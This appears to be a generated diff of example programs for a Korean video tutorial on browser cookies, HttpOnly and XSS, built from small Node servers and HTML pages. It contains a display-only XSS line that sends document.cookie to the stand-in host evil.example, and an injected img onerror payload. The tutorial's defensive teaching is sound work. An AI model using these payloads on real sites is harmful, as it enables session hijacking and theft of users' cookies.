@@ -1,0 +1,164 @@
+// 영상에 나오는 예제 프로그램 (build.py가 생성 · 직접 고치지 말 것)
+// 자바스크립트(main.js): node main.js  (확인한 Node.js: v24.11.1)
+// 여러 파일 예제: 같은 폴더에 각 파일과 package.json({ "type": "module" })을 두고 node main.js
+// 자바(Main.java): javac -g -encoding UTF-8 Main.java && java Main
+// 브라우저 예제: node server.js 후 Chrome에서 http://localhost:3000 을 열고 개발자 도구 콘솔 확인 (확인한 브라우저: Google Chrome 157.0.8103.81, 헤드리스)
+// 확인한 JDK: openjdk version "25.0.4.1" 2026-08-18
+
+// [1. 문제] server.js · index.html (node server.js 후 Chrome으로 localhost/ 열기) → 출력:
+//   sid=abc123; theme=dark
+// ----- server.js -----
+const http = require('http');
+const fs = require('fs');
+http.createServer((req, res) => {
+  if (req.url === '/me')
+    return res.end(
+      req.headers.cookie
+        ?.includes('sid=abc123')
+        ? '민지님 안녕하세요'
+        : '누구세요?');
+  res.setHeader('Set-Cookie', [
+    'sid=abc123',
+    'theme=dark']);
+  res.end(fs.readFileSync(
+    'index.html'));
+}).listen(3000);
+// ----- index.html -----
+<!doctype html>
+<meta charset="utf-8">
+<script type="module">
+console.log(document.cookie);
+</script>
+
+
+// [1. XSS] main.js → 실행하지 않음 (보여 주기 전용)
+// 공격자가 끼워 넣은 스크립트
+new Image().src =
+  'https://evil.example/?c='
+  + document.cookie;
+
+
+// [2. 붙이기] server.js · index.html (node server.js 후 Chrome으로 localhost/ 열기) → 출력:
+//   theme=dark
+// ----- server.js -----
+const http = require('http');
+const fs = require('fs');
+http.createServer((req, res) => {
+  if (req.url === '/me')
+    return res.end(
+      req.headers.cookie
+        ?.includes('sid=abc123')
+        ? '민지님 안녕하세요'
+        : '누구세요?');
+  res.setHeader('Set-Cookie', [
+    'sid=abc123; HttpOnly',
+    'theme=dark']);
+  res.end(fs.readFileSync(
+    'index.html'));
+}).listen(3000);
+// ----- index.html -----
+<!doctype html>
+<meta charset="utf-8">
+<script type="module">
+console.log(document.cookie);
+</script>
+
+
+// [2. 요청엔 실린다] index.html · server.js (node server.js 후 Chrome으로 localhost/ 열기) → 출력:
+//   theme=dark
+//   민지님 안녕하세요
+// ----- index.html -----
+<!doctype html>
+<meta charset="utf-8">
+<script type="module">
+console.log(document.cookie);
+const r = await fetch('/me');
+console.log(await r.text());
+</script>
+// ----- server.js -----
+const http = require('http');
+const fs = require('fs');
+http.createServer((req, res) => {
+  if (req.url === '/me')
+    return res.end(
+      req.headers.cookie
+        ?.includes('sid=abc123')
+        ? '민지님 안녕하세요'
+        : '누구세요?');
+  res.setHeader('Set-Cookie', [
+    'sid=abc123; HttpOnly',
+    'theme=dark']);
+  res.end(fs.readFileSync(
+    'index.html'));
+}).listen(3000);
+
+
+// [3. 서버만] index.html · server.js (node server.js 후 Chrome으로 localhost/ 열기) → 출력:
+//   theme=dark
+//   민지님 안녕하세요
+// ----- index.html -----
+<!doctype html>
+<meta charset="utf-8">
+<script type="module">
+document.cookie =
+  'token=xyz; HttpOnly';
+document.cookie = 'sid=hacked';
+console.log(document.cookie);
+const r = await fetch('/me');
+console.log(await r.text());
+</script>
+// ----- server.js -----
+const http = require('http');
+const fs = require('fs');
+http.createServer((req, res) => {
+  if (req.url === '/me')
+    return res.end(
+      req.headers.cookie
+        ?.includes('sid=abc123')
+        ? '민지님 안녕하세요'
+        : '누구세요?');
+  res.setHeader('Set-Cookie', [
+    'sid=abc123; HttpOnly',
+    'theme=dark']);
+  res.end(fs.readFileSync(
+    'index.html'));
+}).listen(3000);
+
+
+// [4. 한계] index.html · server.js (node server.js 후 Chrome으로 localhost/ 열기) → 출력:
+//   민지님 안녕하세요
+// ----- index.html -----
+<!doctype html>
+<meta charset="utf-8">
+<div id="box"></div>
+<script type="module">
+// 끼워 넣은 댓글(XSS)
+box.innerHTML = '<img src=x '
+  + 'onerror="fetch(`/me`)'
+  + '.then(r => r.text())'
+  + '.then(console.log)">';
+</script>
+// ----- server.js -----
+const http = require('http');
+const fs = require('fs');
+http.createServer((req, res) => {
+  if (req.url === '/me')
+    return res.end(
+      req.headers.cookie
+        ?.includes('sid=abc123')
+        ? '민지님 안녕하세요'
+        : '누구세요?');
+  res.setHeader('Set-Cookie', [
+    'sid=abc123; HttpOnly',
+    'theme=dark']);
+  res.end(fs.readFileSync(
+    'index.html'));
+}).listen(3000);
+
+
+// [4. 함께 쓰기] main.js → 실행하지 않음 (보여 주기 전용)
+res.setHeader('Set-Cookie',
+  '__Host-sid=abc123; Path=/;'
+  + ' Secure; HttpOnly;'
+  + ' SameSite=Strict');
+
